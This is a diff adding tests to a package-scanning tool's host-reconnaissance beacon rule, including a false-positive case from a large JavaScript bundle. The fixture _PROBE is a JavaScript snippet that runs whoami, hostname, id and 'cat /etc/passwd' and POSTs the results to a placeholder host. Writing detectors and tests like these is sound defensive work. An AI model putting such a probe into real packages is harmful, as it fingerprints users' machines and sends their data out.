@@ -87,6 +87,40 @@ def test_host_recon_beacon(tmp_path: Path) -> None:
     assert "ST-INSTALL-HOST-RECON-BEACON" in ids
 
 
+_MAIN = json.dumps({"name": "x", "version": "1.0.0", "main": "lib/index.js"})
+_PROBE = ("(function () {\n  const cp = require('child_process');\n"
+          "  const d = ['whoami', 'hostname', 'id', 'cat /etc/passwd'].map(cp.execSync);\n"
+          "  fetch('https://c.fixture.invalid/', { method: 'POST', body: d.join() });\n})();\n")
+_FILLER = "var pad = { title: 'x', run: function (a) { return a + 1; } };\n"
+
+
+def test_host_recon_beacon_in_a_main_file(tmp_path: Path) -> None:
+    # Loaded by require() or import: no install hook needed. Found alone, and inside a big bundle.
+    for name, js in {"a": _PROBE, "b": _FILLER * 2000 + _PROBE + _FILLER * 2000}.items():
+        ids = _ids(tmp_path / name, {"package.json": _MAIN, "lib/index.js": js})
+        assert "ST-INSTALL-HOST-RECON-BEACON" in ids, name
+
+
+def test_host_recon_beacon_reads_spread_over_a_bundle(tmp_path: Path) -> None:
+    # 2026-12-20, npm:@cleocode/adapters: a 53,000-line bundle with a tool called whoami, zod's
+    # "hostname" format, "id" in its schemas and process.cwd(), called malicious. No install hook.
+    parts = ["(function (util) {\n  util.a = 1;\n})({});\n",
+             "var tool = { operation: 'whoami' };\n",
+             "var fmt = format('hostname', re.hostname);\n",
+             "var schema = { required: ['id', 'title'] };\n",
+             "var dir = process.cwd();\n", "var load = (u) => fetch(u);\n"]
+    spread = (_FILLER * 200).join(parts)
+    files = {"package.json": _MAIN, "lib/index.js": spread}
+    assert "ST-INSTALL-HOST-RECON-BEACON" not in _ids(tmp_path / "a", files)
+    # An install hook runs the file on every install: there the distance is no excuse.
+    hook = json.dumps({"name": "x", "scripts": {"postinstall": "node lib/index.js"}})
+    files = {"package.json": hook, "lib/index.js": spread}
+    assert "ST-INSTALL-HOST-RECON-BEACON" in _ids(tmp_path / "b", files)
+    # The same words close together in a small main file stay a finding.
+    files = {"package.json": _MAIN, "lib/index.js": "".join(parts)}
+    assert "ST-INSTALL-HOST-RECON-BEACON" in _ids(tmp_path / "c", files)
+
+
 def test_host_recon_beacon_lookalikes(tmp_path: Path) -> None:
     assert "ST-INSTALL-HOST-RECON-BEACON" not in _ids(tmp_path / "a", {"setup.py": _SETUP})
     two = ("import getpass, urllib.request\n"
